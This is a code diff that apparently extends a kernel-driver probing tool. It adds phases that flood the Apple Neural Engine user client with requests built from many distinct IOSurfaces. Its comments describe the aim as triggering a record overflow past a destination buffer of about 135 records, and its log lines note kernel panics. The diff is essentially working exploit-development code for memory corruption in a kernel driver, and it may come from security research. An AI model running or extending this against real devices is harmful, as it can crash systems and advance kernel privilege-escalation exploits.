@@ -3917,6 +3917,68 @@ static void ane_req_probe(void)
         usleep(100000);
     }
     sum_line("anereq: sweep done sent=%d - PANIC=hit", sent);
+
+    // Phase 5: DISTINCT IOSurfaces per buffer -> real matched-buffer count.
+    // If kernel dedups by surfaceId, same-surface sweeps above never raised
+    // desc+0xbe0. 220 surfaces x sequential symbolIndex -> count vs dest
+    // capacity (~135 records @ obj+0xca8) is the record-overflow test.
+    enum { MAXSURF = 224 };
+    IOSurfaceRef surfs[MAXSURF];
+    uint32_t surfIDs[MAXSURF];
+    int nsurf = 0;
+    for (int i = 0; i < MAXSURF; i++) {
+        surfs[i] = ane_mk_surface(0x1000, 0x1000);
+        if (!surfs[i]) break;
+        surfIDs[i] = IOSurfaceGetID(surfs[i]);
+        nsurf++;
+    }
+    log_line("[i] anereq: phase5 nsurf=%d\n", nsurf);
+    int pcnts[] = { 64, 100, 130, 140, 160, 200, nsurf };
+    for (int ci = 0; ci < 7; ci++) {
+        int n = pcnts[ci];
+        if (n > nsurf || n > 255) continue;
+        for (int pi = 0; pi < 4; pi++) {
+            memset(rq, 0, sizeof(*rq));
+            rq->programHandle = ph;
+            rq->procedureId = pi;
+            rq->total_OutputBuffers = 1;
+            rq->outputBufferSurfaceId[0] = surfIDs[0];
+            rq->weightsBufferSurfaceId = wID;
+            rq->total_InputBuffers = n;
+            for (int k = 0; k < n; k++) {
+                rq->inputBufferSurfaceId[k] = surfIDs[k];
+                rq->inputBufferSymbolIndex[k] = (char)(k & 0xff);
+            }
+            kern_return_t kr6 = IOConnectCallAsyncMethod(conn, 2, wake,
+                NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+            log_line("[i] anereq: p5 n=%d proc=%d kr=%#x sent=%d\n",
+                     n, pi, kr6, ++sent);
+            usleep(80000);
+        }
+    }
+    // Phase 6: same but output buffers distinct surfaces too
+    for (int ci = 2; ci < 6; ci++) {
+        int n = pcnts[ci];
+        if (n > nsurf) continue;
+        memset(rq, 0, sizeof(*rq));
+        rq->programHandle = ph;
+        rq->total_InputBuffers = 2;
+        rq->inputBufferSurfaceId[0] = surfIDs[0];
+        rq->inputBufferSurfaceId[1] = surfIDs[1];
+        rq->inputBufferSymbolIndex[0] = 0;
+        rq->inputBufferSymbolIndex[1] = 1;
+        rq->weightsBufferSurfaceId = wID;
+        rq->total_OutputBuffers = n;
+        for (int k = 0; k < n; k++) {
+            rq->outputBufferSurfaceId[k] = surfIDs[k];
+            rq->OutputBuffers[k] = (char)(k & 0xff);
+        }
+        kern_return_t kr7 = IOConnectCallAsyncMethod(conn, 2, wake,
+            NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+        log_line("[i] anereq: p6 outbufs n=%d kr=%#x sent=%d\n", n, kr7, ++sent);
+        usleep(80000);
+    }
+    sum_line("anereq: phase5/6 done sent=%d", sent);
     free(rq);
     IOServiceClose(conn);
     log_line("[i] anereq: done\n");
